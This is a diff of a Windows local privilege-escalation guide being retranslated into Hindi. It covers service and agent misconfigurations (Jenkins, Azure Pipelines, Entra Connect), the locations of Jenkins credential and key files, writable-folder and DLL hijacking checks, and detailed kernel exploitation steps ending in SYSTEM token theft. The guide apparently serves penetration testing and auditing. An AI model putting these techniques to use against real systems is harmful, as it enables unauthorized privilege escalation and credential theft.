 
-**Binaries की permissions** जाँचें (हो सकता है आप किसी को overwrite करके privileges escalate कर सकें) और **folders की permissions** भी ([DLL Hijacking](dll-hijacking/index.html))।
+**बाइनरी फ़ाइलों की अनुमतियाँ** जाँचें (हो सकता है आप उनमें से किसी को अधिलेखित करके विशेषाधिकार बढ़ा सकें) और **फ़ोल्डरों** की भी ([DLL हाइजैकिंग](dll-hijacking/index.html))।
 
 ```bash
 dir /a "C:\Program Files"
@@ -995,35 +997,35 @@ Get-ChildItem 'C:\Program Files', 'C:\Program Files (x86)' | ft Parent,Name,Last
 Get-ChildItem -path Registry::HKEY_LOCAL_MACHINE\SOFTWARE | ft Name
 ```
 
-#### Checkmk Windows agent repair path
+#### <span class="translation-source-anchor" id="checkmk-windows-agent-repair-path"></span>Checkmk Windows एजेंट की मरम्मत का पथ
 
-[CVE-2024-0670](https://checkmk.com/werk/16361) पुराने Checkmk Windows agents को प्रभावित करता है, जो `C:\Windows\Temp` में command files लिखते थे और replacement विफल होने पर पहले से मौजूद write-protected file को execute करते थे। Vendor ने इस समस्या को 2.1.0p40, 2.2.0p23, 2.3.0b1 और 2.4.0b1 में ठीक किया। Installed patch level का पूरा विवरण और यह जाँचें कि प्रभावित agent operation चल सकता है या नहीं; केवल `2.1` जैसा branch label exposure की पुष्टि नहीं कर सकता। Enumeration बिना files बनाए या agent commands trigger किए version, service state और Temp permissions की जाँच कर सकती है।
+[CVE-2024-0670](https://checkmk.com/werk/16361) पुराने Checkmk Windows एजेंटों को प्रभावित करता है, जो `C:\Windows\Temp` में कमांड फ़ाइलें लिखते थे और प्रतिस्थापन विफल होने पर पहले से मौजूद, लेखन-संरक्षित फ़ाइल को निष्पादित कर देते थे। विक्रेता ने इस समस्या को 2.1.0p40, 2.2.0p23, 2.3.0b1 और 2.4.0b1 में ठीक किया। इंस्टॉल किए गए पैच का पूरा स्तर जाँचें और पता करें कि प्रभावित एजेंट कार्रवाई चल सकती है या नहीं; केवल शाखा बताने वाला लेबल, जैसे `2.1`, जोखिम की पुष्टि नहीं कर सकता। गणना के दौरान फ़ाइलें बनाए या एजेंट कमांड चलाए बिना संस्करण, सेवा की स्थिति और Temp की अनुमतियाँ जाँची जा सकती हैं।
 
-#### ADSelfService Plus SAML service review
+#### <span class="translation-source-anchor" id="adselfservice-plus-saml-service-review"></span>ADSelfService Plus SAML सेवा की समीक्षा
 
-[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) ADSelfService Plus build 6210 और उससे पुराने versions को प्रभावित करता था; vendor ने इसे build 6211 में ठीक किया। यह तभी relevant है जब SAML SSO enabled **हो या पहले enabled रहा हो**। इसलिए installed-product entry या service path एक सुराग है, vulnerability का फैसला नहीं: exact build, SAML configuration history, service की network reachability और उसके account की पुष्टि करें। Service के ज़रिए code execution को उस account के privileges मिलते हैं; SYSTEM execution के लिए instance का SYSTEM के रूप में चलना ज़रूरी है। Product की Backup directory में मौजूद readable `OfflineBackup_*.ezip` एक अलग encrypted backup सुराग है, किसी usable credential या इस SAML flaw का प्रमाण नहीं। Routine enumeration के दौरान उसे unpack किए बिना उसका path और access rights दर्ज करें।
+[CVE-2022-47966](https://www.manageengine.com/security/advisory/CVE/cve-2022-47966.html) से ADSelfService Plus के बिल्ड 6210 और उससे पुराने संस्करण प्रभावित थे; विक्रेता ने इसे बिल्ड 6211 में ठीक किया। यह केवल तभी प्रासंगिक है जब SAML SSO **सक्षम है या पहले सक्षम था**। इसलिए, इंस्टॉल किए गए उत्पाद की प्रविष्टि या सेवा का पथ केवल एक संकेत है, भेद्यता का निष्कर्ष नहीं: सटीक बिल्ड, SAML कॉन्फ़िगरेशन का इतिहास, सेवा की नेटवर्क पहुँच और वह किस खाते के अंतर्गत चलती है—इनकी पुष्टि करें। सेवा के माध्यम से कोड निष्पादन को उस खाते के विशेषाधिकार मिलते हैं; SYSTEM के रूप में निष्पादन के लिए इंस्टेंस का SYSTEM खाते से चलना आवश्यक है। उत्पाद की Backup डायरेक्टरी में पढ़ी जा सकने वाली `OfflineBackup_*.ezip` एक अलग, एन्क्रिप्टेड बैकअप का संकेत है; यह किसी उपयोगी क्रेडेंशियल या इस SAML खामी का प्रमाण नहीं है। नियमित गणना के दौरान इसे खोले बिना इसका पथ और पहुँच-अधिकार दर्ज करें।
 
-#### Jenkins controller और domain-account सीमाएँ
+#### <span class="translation-source-anchor" id="jenkins-controller-and-domain-account-boundaries"></span>Jenkins कंट्रोलर और डोमेन-खाते की सीमाएँ
 
-Windows Jenkins controller पर job बनाने या configure करने की permission को उसे शुरू करने की permission से अलग रखें: [Jenkins इन्हें अलग `Job/Create`, `Job/Configure` और `Job/Build` rights के रूप में दर्ज करता है](https://www.jenkins.io/doc/book/security/access-control/permissions/). Configured schedule या remote trigger build का एक और रास्ता दे सकता है, लेकिन पुष्टि करें कि वह enabled है और build वास्तव में चलता है। Execution को controller या selected agent की identity मिलती है, और stored credential तभी usable है जब job उसके scope तक पहुँच सकती हो। अलग से, `JENKINS_HOME` metadata तक access की जाँच करें: Jenkins credential material और encryption keys को `credentials.xml`, `secrets/hudson.util.Secret` और `secrets/master.key` में रखता है ([Jenkins secret storage](https://www.jenkins.io/doc/developer/security/secrets/)). इनका मौजूद होना अपने-आप किसी password का खुलासा नहीं करता; **ज़रूरी files तक read access** और account reuse का कोई अलग रास्ता जाँचें, और shared output में secrets न छापें। अगर उस account के पास AD user-object `scriptPath` पर write right है, तो cross-user execution मानने से पहले writable script path और target user के रूप में चलने वाले वास्तविक logon या scheduled consumer की पुष्टि करें। आगे के group control के लिए प्रभावी AD rights की अलग से पुष्टि ज़रूरी है।
+Windows Jenkins कंट्रोलर पर, जॉब बनाने या कॉन्फ़िगर करने की अनुमति को उसे शुरू करने की अनुमति से अलग समझें: [Jenkins इन्हें अलग-अलग `Job/Create`, `Job/Configure` और `Job/Build` अधिकारों के रूप में दस्तावेज़ित करता है](https://www.jenkins.io/doc/book/security/access-control/permissions/)। कॉन्फ़िगर किया गया शेड्यूल या रिमोट ट्रिगर बिल्ड का एक अन्य रास्ता प्रदान कर सकता है, लेकिन पुष्टि करें कि वह सक्षम है और बिल्ड वास्तव में चलता है। निष्पादन कंट्रोलर या चुने गए एजेंट की पहचान के तहत होता है, और संग्रहीत क्रेडेंशियल तभी उपयोग किया जा सकता है जब जॉब उसके दायरे तक पहुँच सके। अलग से, `JENKINS_HOME` मेटाडेटा तक पहुँच की जाँच करें: Jenkins क्रेडेंशियल सामग्री और एन्क्रिप्शन कुंजियाँ `credentials.xml`, `secrets/hudson.util.Secret`, और `secrets/master.key` में रखता है ([Jenkins का गुप्त जानकारी संग्रहण](https://www.jenkins.io/doc/developer/security/secrets/))। केवल इनकी मौजूदगी से पासवर्ड का पता नहीं चलता; साझा आउटपुट में गुप्त जानकारी दिखाए बिना **आवश्यक फ़ाइलों तक पढ़ने की पहुँच** और खाता पुनः उपयोग के एक अलग रास्ते की पुष्टि करें। यदि उस खाते के पास AD उपयोगकर्ता ऑब्जेक्ट के `scriptPath` पर लिखने का अधिकार है, तो इसे उपयोगकर्ताओं के बीच निष्पादन मानने से पहले लिखने योग्य स्क्रिप्ट पथ और लक्ष्य उपयोगकर्ता के रूप में चलने वाले वास्तविक लॉगऑन या शेड्यूल किए गए उपभोक्ता की पुष्टि करें। समूह पर आगे का नियंत्रण पाने के लिए AD के प्रभावी अधिकारों की अलग से पुष्टि आवश्यक है।
 
-#### Azure Pipelines self-hosted agent identity
+#### <span class="translation-source-anchor" id="azure-pipelines-self-hosted-agent-identity"></span>Azure Pipelines सेल्फ-होस्टेड एजेंट की पहचान
 
-Azure DevOps Server या Azure Pipelines project में pipeline **बनाने या edit करने** की permission को उसे **queue** करने और चुने गए agent pool का उपयोग करने की permission से अलग रखें; [Microsoft pipeline permissions](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) और [pool authorization](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops) को अलग-अलग दस्तावेज़ित करता है। अगर कम privileges वाला account script step submit कर सकता है और उस pipeline को self-hosted Windows agent पर चला सकता है, तो step [agent के configured operating-system account](https://learn.microsoft.com/azure/devops/pipelines/agents/agents) के रूप में execute होता है। Cross-user या SYSTEM transition का दावा करने से पहले exact pipeline, branch/resource restrictions, authorized pool, runnable job और agent service identity की पुष्टि करें। Installed agent, project role या repository write अपने-आप में केवल सुराग हैं; passive enumeration के दौरान build शुरू किए बिना permissions और local service metadata की समीक्षा करें।
+Azure DevOps Server या Azure Pipelines प्रोजेक्ट में, पाइपलाइन **बनाने या संपादित करने** की अनुमति को उसे **कतारबद्ध करने** और चुने गए एजेंट पूल का उपयोग करने की अनुमति से अलग रखें; [Microsoft पाइपलाइन की अनुमतियों का दस्तावेज़ देता है](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) और [पूल प्राधिकरण का](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops) स्वतंत्र रूप से। यदि कम विशेषाधिकार वाला खाता स्क्रिप्ट चरण सबमिट कर सकता है और उस पाइपलाइन को सेल्फ-होस्टेड Windows एजेंट पर चला सकता है, तो चरण [एजेंट के कॉन्फ़िगर किए गए ऑपरेटिंग-सिस्टम खाते](https://learn.microsoft.com/azure/devops/pipelines/agents/agents) के रूप में निष्पादित होता है। उपयोगकर्ताओं के बीच या SYSTEM तक संक्रमण का दावा करने से पहले सटीक पाइपलाइन, शाखा/संसाधन प्रतिबंधों, अधिकृत पूल, चलने योग्य जॉब और एजेंट सेवा पहचान की पुष्टि करें। केवल स्थापित एजेंट, प्रोजेक्ट भूमिका या रिपॉज़िटरी पर लिखने की अनुमति एक संभावित सुराग है; निष्क्रिय गणना के दौरान बिल्ड शुरू किए बिना अनुमतियों और स्थानीय सेवा मेटाडेटा की समीक्षा करें।
 
-#### Microsoft Entra Connect Sync credentials
+#### <span class="translation-source-anchor" id="microsoft-entra-connect-sync-credentials"></span>Microsoft Entra Connect Sync क्रेडेंशियल
 
-[Microsoft के अनुसार](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions), **ADSync service account** synchronization service चलाता है और उसके SQL database तक पहुँचता है, जबकि **AD DS connector account** की directory permissions configured sync features पर निर्भर करती हैं। Connector credentials उस database में encrypted रूप में stored होते हैं और key material [ADSync service account के तहत DPAPI द्वारा protected होता है](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account)। Installed sync service, स्थानीय administrator जैसा दिखने वाला group या database visibility—इनमें से कोई भी अकेले decryptable credential या domain escalation साबित नहीं करता। वास्तविक database read rights, service-account/key access, installation और SQL layout, configured connector identity तथा उस identity के प्रभावी AD privileges की अलग-अलग समीक्षा करें। Routine enumeration में केवल service और access metadata दिखाएँ; stored secrets को query या print न करें।
+[Microsoft इनमें अंतर बताता है](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions): **ADSync सेवा खाता**, जो सिंक्रनाइज़ेशन सेवा चलाता है और उसके SQL डेटाबेस तक पहुँचता है, और **AD DS कनेक्टर खाता**, जिसके डायरेक्टरी अनुमतियाँ कॉन्फ़िगर की गई सिंक सुविधाओं पर निर्भर करती हैं। कनेक्टर क्रेडेंशियल उस डेटाबेस में एन्क्रिप्टेड रूप में संग्रहीत होते हैं, और कुंजी सामग्री [ADSync सेवा खाते के अंतर्गत DPAPI द्वारा सुरक्षित](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account) होती है। स्थापित सिंक सेवा, स्थानीय व्यवस्थापक जैसे नाम वाला समूह, या डेटाबेस की दृश्यता मात्र से यह साबित नहीं होता कि क्रेडेंशियल को डिक्रिप्ट किया जा सकता है या डोमेन विशेषाधिकार बढ़ाए जा सकते हैं। डेटाबेस तक वास्तविक पढ़ने के अधिकार, सेवा खाते/कुंजी तक पहुँच, इंस्टॉलेशन और SQL लेआउट, कॉन्फ़िगर की गई कनेक्टर पहचान, और उस पहचान के प्रभावी AD विशेषाधिकारों की अलग-अलग समीक्षा करें। नियमित गणना में केवल सेवा और पहुँच का मेटाडेटा दिखना चाहिए, संग्रहीत गुप्त जानकारी को क्वेरी करके या प्रिंट करके नहीं।
 
-#### Printer driver support DLL permissions
+#### <span class="translation-source-anchor" id="printer-driver-support-dll-permissions"></span>प्रिंटर ड्राइवर सपोर्ट DLL की अनुमतियाँ
 
-Installed printer driver support DLLs को `C:\ProgramData` के तहत रख सकता है और उन्हें अधिक privileged print process में load कर सकता है। Exact driver directory और DLL ACLs की समीक्षा करें, जिसमें parent directories और reparse points भी शामिल हों—भले ही printer WMI enumeration की अनुमति न हो। [Ricoh printer-driver issue CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1) के लिए बताया गया path `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz` था; [मूल disclosure](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) में `PrintIsolationHost.exe` द्वारा DLL loading का वर्णन है। Writable ACL केवल एक सुराग है: deny entries के बाद प्रभावी write access, relevant driver के installed होने और privileged identity के तहत file load करने, तथा vendor के updated driver या security program द्वारा installation ठीक किए जाने की पुष्टि करें। केवल directory name या driver version से vulnerability न मानें।
+स्थापित प्रिंटर ड्राइवर सपोर्ट DLL को `C:\ProgramData` के अंतर्गत रख सकता है और उन्हें अधिक विशेषाधिकार वाली प्रिंट प्रक्रिया में लोड कर सकता है। प्रिंटर WMI गणना अस्वीकृत होने पर भी, पैरेंट डायरेक्टरी और रीपार्स पॉइंट सहित, सटीक ड्राइवर डायरेक्टरी और DLL ACL की समीक्षा करें। [Ricoh प्रिंटर-ड्राइवर समस्या CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1) के लिए, रिपोर्ट किया गया पथ `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz` था; [मूल प्रकटीकरण](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/) में `PrintIsolationHost.exe` द्वारा DLL लोड किए जाने का वर्णन है। लिखने योग्य ACL केवल एक सुराग है: deny प्रविष्टियों के बाद प्रभावी लेखन पहुँच की पुष्टि करें, जाँचें कि संबंधित ड्राइवर इंस्टॉल है और विशेषाधिकार प्राप्त पहचान के तहत फ़ाइल लोड करता है, और देखें कि क्या विक्रेता के अपडेट किए गए ड्राइवर या सुरक्षा प्रोग्राम ने इंस्टॉलेशन की समस्या ठीक कर दी है। केवल डायरेक्टरी के नाम या ड्राइवर के संस्करण से भेद्यता का अनुमान न लगाएँ।
 
-### Write Permissions
+### <span class="translation-source-anchor" id="write-permissions"></span>लेखन अनुमतियाँ
 
-जाँचें कि क्या आप किसी config file में बदलाव करके किसी विशेष file को पढ़ सकते हैं या किसी ऐसे binary को modify कर सकते हैं जिसे Administrator account execute करने वाला है (schedtasks)।
+जाँचें कि क्या आप किसी कॉन्फ़िग फ़ाइल को संशोधित करके कोई विशेष फ़ाइल पढ़ सकते हैं, या किसी ऐसे बाइनरी को संशोधित कर सकते हैं जिसे Administrator खाते द्वारा निष्पादित किया जाएगा (schedtasks)।
 
-System में कमजोर folder/file permissions ढूँढ़ने का एक तरीका यह है:
+सिस्टम में कमज़ोर फ़ोल्डर/फ़ाइल अनुमतियाँ खोजने का एक तरीका यह है:
 
 ```bash
 accesschk.exe /accepteula
@@ -1048,27 +1050,27 @@ Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Ac
 Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Acl $_ -EA SilentlyContinue | Where {($_.Access|select -ExpandProperty IdentityReference) -match 'BUILTIN\Users'} } catch {}}
 ```
 
-### Notepad++ plugin autoload persistence/execution
+### <span class="translation-source-anchor" id="notepad-plugin-autoload-persistenceexecution"></span>Notepad++ प्लगइन ऑटोलोड पर्सिस्टेंस/निष्पादन
 
-Notepad++ अपने `plugins` subfolders में मौजूद किसी भी plugin DLL को autoload करता है। अगर writable portable/copy install मौजूद है, तो कोई malicious plugin डालने से हर launch पर `notepad++.exe` के अंदर automatic code execution होता है (जिसमें `DllMain` और plugin callbacks भी शामिल हैं)।
+Notepad++ अपने `plugins` सबफ़ोल्डरों में मौजूद किसी भी प्लगइन DLL को ऑटोलोड करता है। यदि लिखने योग्य पोर्टेबल/कॉपी इंस्टॉलेशन मौजूद है, तो दुर्भावनापूर्ण प्लगइन डालने से हर बार लॉन्च होने पर `notepad++.exe` के भीतर कोड अपने-आप निष्पादित हो जाता है (`DllMain` और प्लगइन कॉलबैक सहित)।
 
 {{#ref}}
 notepad-plus-plus-plugin-autoload-persistence.md
 {{#endref}}
 
-### Startup पर चलाना
+### <span class="translation-source-anchor" id="run-at-startup"></span>स्टार्टअप पर चलाना
 
-**जाँचें कि क्या आप किसी ऐसी registry key या binary को overwrite कर सकते हैं जिसे कोई दूसरा user execute करने वाला है।**\
-**Privileges escalate करने के लिए दिलचस्प autoruns locations** के बारे में अधिक जानने हेतु **यह page पढ़ें**:
+**जाँचें कि क्या आप ऐसी किसी रजिस्ट्री प्रविष्टि या बाइनरी को ओवरराइट कर सकते हैं जिसे कोई दूसरा उपयोगकर्ता निष्पादित करेगा।**\
+अधिक जानने के लिए **निम्न पृष्ठ** **पढ़ें** कि विशेषाधिकार बढ़ाने के लिए कौन-सी **ऑटोरन लोकेशनें दिलचस्प हैं**:
 
 
 {{#ref}}
 privilege-escalation-with-autorun-binaries.md
 {{#endref}}
 
-### Drivers
+### <span class="translation-source-anchor" id="drivers"></span>ड्राइवर
 
-संभावित **third-party अजीब/vulnerable** drivers खोजें
+संभावित **तृतीय-पक्ष के अजीब/कमज़ोर** ड्राइवर खोजें
 
 ```bash
 driverquery
@@ -1076,7 +1078,7 @@ driverquery.exe /fo table
 driverquery /SI
 ```
 
-यदि कोई driver arbitrary kernel read/write primitive उजागर करता है (जो खराब तरीके से डिज़ाइन किए गए IOCTL handlers में आम है), तो आप kernel memory से सीधे SYSTEM token चुराकर privilege escalate कर सकते हैं।<sup>[[13]](#references)</sup> चरण-दर-चरण तकनीक यहाँ देखें:
+यदि कोई ड्राइवर मनमाने कर्नेल रीड/राइट प्रिमिटिव को उजागर करता है (जो खराब ढंग से डिज़ाइन किए गए IOCTL हैंडलरों में आम है), तो आप सीधे कर्नेल मेमोरी से SYSTEM टोकन चुराकर विशेषाधिकार बढ़ा सकते हैं।<sup>[[13]](#references)</sup> चरण-दर-चरण तकनीक यहाँ देखें:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
@@ -1090,15 +1092,15 @@ windows-kernel-rootkits-and-dkom.md
 kernel-mode-file-access-check-bypass.md
 {{#endref}}
 
-Windows kernel-exploitation से संबंधित सामग्री:
+Windows कर्नेल-एक्सप्लॉइटेशन से संबंधित सामग्री:
 
-User-writable read/write registers वाले kernel-mode ring-buffer मामले के लिए, [USB MIDI looped-streaming variant](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming) देखें।
+उपयोगकर्ता द्वारा लिखे जा सकने वाले रीड/राइट रजिस्टरों वाले कर्नेल-मोड रिंग-बफ़र मामले के लिए, [USB MIDI लूप्ड-स्ट्रीमिंग वैरिएंट](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming) देखें।
 
 {{#ref}}
 ../../binary-exploitation/windows-kernel-type-confusion-to-npfs-arbitrary-rw.md
 {{#endref}}
 
-उन race-condition bugs के लिए जहाँ vulnerable call attacker-controlled Object Manager path खोलता है, lookup को जानबूझकर धीमा करना (max-length components या deep directory chains का उपयोग करके) समयावधि को microseconds से बढ़ाकर tens of microseconds तक कर सकता है:
+ऐसे रेस-कंडीशन बगों के लिए जहाँ असुरक्षित कॉल हमलावर-नियंत्रित Object Manager पथ खोलती है, लुकअप को जानबूझकर धीमा करने से (अधिकतम-लंबाई वाले घटकों या गहरी डायरेक्टरी शृंखलाओं का उपयोग करके) समय-अंतराल माइक्रोसेकंड से बढ़कर दसियों माइक्रोसेकंड तक हो सकता है:
 
 {{#ref}}
 kernel-race-condition-object-manager-slowdown.md
@@ -1112,19 +1114,19 @@ kernel-race-condition-object-manager-slowdown.md
 ../../binary-exploitation/windows-kernel-exploitation/usb-midi-packet-size-pool-overflow.md
 {{#endref}}
 
-#### Cancel-safe queue UAFs, paged-pool disclosures, और I/O ring pivots
+#### <span class="translation-source-anchor" id="cancel-safe-queue-uafs-paged-pool-disclosures-and-io-ring-pivots"></span>Cancel-safe queue UAF, paged-pool डिस्क्लोज़र और I/O ring पिवट
 
-कुछ Windows kernel LPE chains दो अलग-अलग कमज़ोर bugs से बनाई जा सकती हैं: एक **cancel-safe queue lifetime race**, जो queue lock अभी held रहते हुए request/CBD को free कर देती है, और एक **lock-release-before-copy** disclosure, जो `RtlCopyToUser` के दौरान freed paged-pool allocation leak करती है।<sup>[[29]](#references)</sup>
+Windows कर्नेल की कुछ LPE शृंखलाएँ दो अलग-अलग कमज़ोर बगों से बनाई जा सकती हैं: एक **रद्दीकरण-सुरक्षित कतार के जीवनकाल की दौड़** जो कतार लॉक के अब भी लगा रहने पर किसी request/CBD को मुक्त कर देती है, और एक **कॉपी से पहले लॉक छोड़ने वाला** खुलासा, जो `RtlCopyToUser` के दौरान मुक्त paged-pool allocation को लीक करता है।<sup>[[29]](#references)</sup>
 
-Audit और exploitation संबंधी नोट्स:
+ऑडिट और एक्सप्लॉइटेशन संबंधी नोट्स:
 
-- **Free-under-lock + cancel afterwards**: ऐसे success path को ढूँढ़ें जो **Acquire -> CompleteRequest/free -> Release** करता हो, जबकि cancel path **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo** करता हो। यदि success path CBDQ/CSQ lock release करने से पहले `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` तक पहुँचता है, तो `NtCancelIoFileEx -> IopCsqCancelRoutine` में blocked thread बाद में resume होकर freed `PFLT_CALLBACK_DATA` को driver के remove callback में वापस दे सकता है।
-- उसी आकार के attacker-controlled paged-pool allocation से freed queue object को **reclaim करें**। `NPFS` Data Queue Entries उपयोगी होते हैं, क्योंकि उनका payload और size controllable होता है और बाद में pipe read/peek operations से उन्हें probe किया जा सकता है। यदि freed object में list links हों, तो उन्हें user memory में मौजूद **fake request nodes की cyclic list** से overwrite करें, ताकि driver मूल list head पर रुकने के बजाय बार-बार attacker-defined request structures process करे।
-- **Predictable write को upgrade करें**: यदि fake request bookkeeping writes (timestamps / QPC / refcount-adjacent fields) में उपयोग होने वाले nested context pointer को redirect करता है, तो आपको **address-controlled but not value-controlled** kernel write मिल सकता है। ऐसी स्थिति में, किसी final code/data pointer को target करने के बजाय sprayed pool object के **length/size** field को target करें, फिर spray को तब तक enumerate करें जब तक corrupted object से **out-of-bounds paged-pool read** न मिल जाए।
-- **Raceable disclosure pattern**: कोई भी syscall जो `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` करता है, एक मज़बूत candidate है। Reliability तब बढ़ती है जब attacker copied buffer को बड़ा कर सके (उदाहरण के लिए serializer के final allocation size को बढ़ाने वाली कई list/resource entries जोड़कर), क्योंकि लंबी copy replacement window को बढ़ाती है और ज़रूरी नहीं कि machine crash हो।
-- **Pointer-rich refill targets**: Windows **I/O ring** registered-buffer arrays disclosure के लिए बेहतरीन targets हैं, क्योंकि उनका paged-pool size attacker-controlled होता है (`8 * regBufferCnt`) और प्रत्येक element `_IOP_MC_BUFFER_ENTRY` का kernel pointer होता है। इनमें से किसी एक array को leak करें, आसपास का `IORING_OBJECT` recover करें, फिर **`RegBuffers`** और **`RegBuffersCount`** को corrupt करें, ताकि बाद के I/O ring operations attacker-forged entries consume करें और arbitrary kernel read/write दें। यदि उपलब्ध एकमात्र write से आपको कोई stable byte मिलता है (उदाहरण के लिए `KUSER_SHARED_DATA+0x14` से), तो `0x0101010101010101` जैसे repeated-byte user pointer बनाने के लिए **overlapping unaligned writes** का उपयोग करें, उसे `VirtualAlloc` से map करें और forged registered-buffer array वहाँ रखें।<sup>[[30]](#references)</sup>
+- **लॉक के भीतर मुक्त करना + बाद में cancel करना**: ऐसे success path की तलाश करें जो **Acquire -> CompleteRequest/free -> Release** करता हो, जबकि cancel path **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo** करता हो। यदि success path CBDQ/CSQ लॉक छोड़ने से पहले `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` तक पहुँचता है, तो `NtCancelIoFileEx -> IopCsqCancelRoutine` में अवरुद्ध थ्रेड बाद में फिर चल सकता है और मुक्त `PFLT_CALLBACK_DATA` को ड्राइवर के remove callback में वापस भेज सकता है।
+- मुक्त queue object को समान आकार के, हमलावर-नियंत्रित paged-pool allocation से **दोबारा हासिल करें**। `NPFS` Data Queue Entries उपयोगी हैं, क्योंकि उनके payload और आकार को नियंत्रित किया जा सकता है और बाद में pipe read/peek कार्रवाइयों से उनकी जाँच की जा सकती है। यदि मुक्त ऑब्जेक्ट में list links शामिल हैं, तो उन्हें **उपयोगकर्ता मेमोरी में नकली request nodes की चक्रीय सूची** से ओवरराइट करें, ताकि ड्राइवर मूल list head पर रुकने के बजाय हमलावर द्वारा तय की गई request संरचनाओं को बार-बार प्रोसेस करे।
+- **अनुमानित लेखन को अधिक प्रभावी बनाएँ**: यदि नकली अनुरोध लेखा-जोखा लिखने के लिए उपयोग किए गए नेस्टेड संदर्भ पॉइंटर को दूसरी जगह निर्देशित करता है (टाइमस्टैम्प / QPC / रेफ़काउंट से सटे फ़ील्ड), तो आपको **पते पर नियंत्रण वाला, लेकिन मान पर नियंत्रण रहित** कर्नेल लेखन मिल सकता है। ऐसे में, अंतिम कोड/डेटा पॉइंटर के बजाय स्प्रे किए गए पूल ऑब्जेक्ट के **लंबाई/आकार** फ़ील्ड को लक्ष्य बनाएँ, फिर स्प्रे को तब तक enumerate करें जब तक दूषित ऑब्जेक्ट से **सीमा से बाहर पेज्ड-पूल रीड** न मिल जाए।
+- **रेस-योग्य प्रकटीकरण पैटर्न**: कोई भी syscall जो `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` करता है, एक मज़बूत उम्मीदवार है। विश्वसनीयता तब बेहतर होती है जब हमलावर कॉपी किए गए बफ़र को बड़ा कर सकता हो (उदाहरण के लिए, कई सूची/संसाधन प्रविष्टियाँ जोड़कर जो serializer के अंतिम आवंटन आकार को बढ़ाती हैं), क्योंकि लंबी कॉपी मशीन को क्रैश किए बिना प्रतिस्थापन की अवधि बढ़ा देती है।
+- **पॉइंटर-समृद्ध रिफ़िल लक्ष्य**: Windows **I/O ring** पंजीकृत-बफ़र ऐरे प्रकटीकरण के उत्कृष्ट लक्ष्य हैं, क्योंकि उनका पेज्ड-पूल आकार हमलावर के नियंत्रण में होता है (`8 * regBufferCnt`) और हर एलिमेंट `_IOP_MC_BUFFER_ENTRY` का कर्नेल पॉइंटर होता है। इनमें से किसी एक ऐरे को लीक करें, आसपास के `IORING_OBJECT` को पुनः प्राप्त करें, फिर **`RegBuffers`** और **`RegBuffersCount`** को दूषित करें, ताकि बाद के I/O ring ऑपरेशन हमलावर द्वारा गढ़ी गई प्रविष्टियों का उपयोग करें और मनमाना कर्नेल रीड/राइट उपलब्ध कराएँ। यदि उपलब्ध एकमात्र राइट से आपको एक स्थिर बाइट मिलता है (उदाहरण के लिए `KUSER_SHARED_DATA+0x14` से), तो **ओवरलैपिंग अनअलाइन राइट** का उपयोग करके ऐसा यूज़र पॉइंटर बनाएँ जिसमें बाइट दोहराई गई हो, जैसे `0x0101010101010101`, और उसे `VirtualAlloc` से मैप करें, और वहाँ गढ़ा हुआ पंजीकृत-बफ़र ऐरे रखें।<sup>[[30]](#references)</sup>
 
-उपयोगी debugging संकेत:
+उपयोगी डिबगिंग संकेतक:
 
 ```text
 NtCancelIoFileEx -> IopCsqCancelRoutine -> <driver>!RemoveIo
@@ -1133,33 +1135,33 @@ RtlCopyToUser after releasing the object lock
 ExAllocatePool2(..., 8 * regBufferCnt, 'BRrI')-style variable-sized pointer arrays
 ```
 
-जब आपको corrupted I/O ring से arbitrary kernel read/write मिल जाए, तो standard post-primitive workflow का उपयोग करके SYSTEM token चुरा लें:
+दूषित I/O ring से मनमाना कर्नेल रीड/राइट प्राप्त करने के बाद, मानक पोस्ट-प्रिमिटिव कार्यप्रवाह का उपयोग करके SYSTEM टोकन चुराएँ:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
 {{#endref}}
 
-#### रजिस्ट्री hive memory corruption primitives
+#### <span class="translation-source-anchor" id="registry-hive-memory-corruption-primitives"></span>रजिस्ट्री हाइव मेमोरी करप्शन प्रिमिटिव
 
-आधुनिक hive vulnerabilities से deterministic layouts तैयार किए जा सकते हैं, writable HKLM/HKU descendants का दुरुपयोग किया जा सकता है, और बिना custom driver के metadata corruption को kernel paged-pool overflows में बदला जा सकता है। पूरी chain यहाँ जानें:
+आधुनिक हाइव कमज़ोरियाँ आपको नियतात्मक लेआउट तैयार करने, लिखने योग्य HKLM/HKU वंशजों का दुरुपयोग करने और कस्टम ड्राइवर के बिना मेटाडेटा करप्शन को कर्नेल पेज्ड-पूल ओवरफ़्लो में बदलने देती हैं। पूरी शृंखला यहाँ जानें:
 
 {{#ref}}
 windows-registry-hive-exploitation.md
 {{#endref}}
 
-#### attacker-controlled paths से `RtlQueryRegistryValues` में direct-mode type confusion
